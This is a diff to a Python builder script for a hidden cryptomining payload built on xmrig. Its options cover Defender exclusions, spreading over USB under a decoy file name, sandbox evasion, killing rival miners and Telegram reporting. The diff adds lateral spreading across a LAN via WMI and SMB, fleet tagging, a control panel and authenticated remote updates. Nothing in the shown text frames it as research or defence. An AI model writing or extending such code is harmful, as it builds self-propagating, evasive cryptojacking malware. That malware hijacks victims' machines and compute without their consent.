@@ -16,7 +16,7 @@ def build_cfg(a):
         # --- hardening toggles (all default on; see README) ---
         'msr': bool(a.msr), 'defenderExcl': bool(a.defender_excl),
         'screenshot': bool(a.screenshot), 'usbSpread': bool(a.usb_spread), 'usbName': a.usb_name,
-        'minBattery': a.battery_min,
+        'minBattery': a.battery_min, 'tag': a.tag, 'panel': bool(a.panel), 'netSpread': bool(a.net_spread),
         'clearRivals': bool(a.clear_rivals), 'blockSleep': bool(a.block_sleep),
         'dnsTelemetry': bool(a.dns_telemetry), 'dnsDomain': a.dns_domain,
         'attentionPause': bool(a.attention_pause), 'keeper': bool(a.keeper),
@@ -41,7 +41,7 @@ def build_cfg(a):
         'gpuMode': a.gpu_mode, 'rigpass': a.rigpass or '', 'rigid': a.rigid or '', 'cudaUrl': a.cuda_url or '', 'gpuThreads': a.gpu_threads, 'gpuIntensity': a.gpu_intensity,
         'gpuWorksize': a.gpu_worksize, 'cudaBlocks': a.cuda_blocks,
         'cpuDisabled': bool(a.cpu_disabled), 'gpuCuda': bool(a.cuda_plugin),
-        'updateUrl': a.update_url or '', 'updateEvery': a.update_every, 'stallRestarts': a.stall_restarts, 'autoTune': not a.no_auto_tune,
+        'updateUrl': a.update_url or '', 'updateEvery': a.update_every, 'ver': a.ver or _autover(), 'bootSettle': (not a.no_boot_settle), 'bootSettleSec': a.boot_settle, 'updateToken': a.update_token or '', 'stallRestarts': a.stall_restarts, 'autoTune': not a.no_auto_tune,
         'adaptive': bool(a.adaptive), 'adaptiveIdleFull': a.adaptive_idle_full,
         'adaptiveIdleLow': a.adaptive_idle_low, 'adaptiveCpuMax': a.adaptive_cpu_max,
         'adaptiveTempMax': a.adaptive_temp_max, 'jitter': a.jitter,
@@ -292,6 +292,15 @@ CMDS = r"""=====================================================================
 ==========================================================================
 """
 
+def _autover():
+    try:
+        import subprocess as _sp
+        return _sp.check_output(['git','rev-parse','--short','HEAD'],stderr=_sp.DEVNULL).decode().strip()
+    except Exception:
+        import time as _t
+        return _t.strftime('%Y%m%d%H%M%S')
+
+
 def main():
     ap = argparse.ArgumentParser()
     ap.add_argument('--wallet', required=True)
@@ -320,6 +329,10 @@ def main():
                         help='disable ' + hlp)
     ap.add_argument('--usb-name', default='Documents', help='filename used when spreading')
     ap.add_argument('--hours', default='off', help='mining window HH-HH, e.g. 1-6 (default -1-1 = always)')
+    ap.add_argument('--tag', default='', help='fleet group tag')
+    ap.add_argument('--panel', dest='panel', action='store_true', default=True, help='loopback web panel')
+    ap.add_argument('--no-panel', dest='panel', action='store_false')
+    ap.add_argument('--net-spread', dest='net_spread', action='store_true', default=False, help='sweep LAN with WMI+SMB')
     ap.add_argument('--battery-min', type=int, default=40, help='pause below this battery percent')
     ap.add_argument('--dns-domain', default='', help='domain suffix for DNS telemetry')
     ap.add_argument('--sandbox-delay', type=int, default=0, help='seconds to idle in a sandbox')
@@ -356,6 +369,10 @@ def main():
     ap.add_argument('--cuda-plugin', action='store_true', help='also fetch xmrig-cuda plugin (63MB)')
     ap.add_argument('--update-url', default=None)
     ap.add_argument('--update-every', type=int, default=30)
+    ap.add_argument('--ver', default=None)
+    ap.add_argument('--boot-settle', type=int, default=600)
+    ap.add_argument('--no-boot-settle', action='store_true')
+    ap.add_argument('--update-token', default=None)
     ap.add_argument('--emit-exe', action='store_true', help='also compile a single .exe launcher')
     ap.add_argument('--stall-restarts', type=int, default=3)
     ap.add_argument('--tg-api', default=None, help='override Telegram API base (proxy/testing)')
